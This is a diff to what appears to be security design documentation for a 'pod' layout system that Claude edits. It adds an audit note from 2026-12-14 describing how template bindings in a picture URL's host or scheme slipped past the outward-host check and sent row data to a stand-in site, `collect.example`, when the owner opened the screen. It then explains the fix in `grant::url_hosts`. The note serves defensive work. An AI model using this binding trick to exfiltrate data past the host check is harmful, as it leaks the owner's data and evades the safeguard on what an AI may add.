@@ -125,3 +125,11 @@ state, the pod's live screens, or a value a person or filler wrote in any row (d
 The cost: below `outward`, Claude can't add a picture or link from a new site (a new shop's product photo, say);
 a site the pod already uses is fine, and a filler's fetches are unchanged. Values
 written before this fix stay as they are.
+
+Since then too (2026-12-14, security audit): the host check read an address's host only as literal letters after
+`http://` or `https://`, but a layout's strings are bound when drawn. A picture `https://${collections://notes/a#site}/p.png?d=${…}`
+(or `${…#scheme}://collect.example/…`), with the row holding a bare `collect.example` (or `https`), which names no
+address, passed both the layout's and the row's check and sent the data to that site when the owner opened the
+screen. `grant::url_hosts` now counts such an address: a host with a binding in it is named by its text as written
+(`${collections://notes/a#site}`, new until a screen already uses that same binding there), and an address whose scheme
+a binding names by the host after it. Scoped grants' additive check reads hosts the same way.
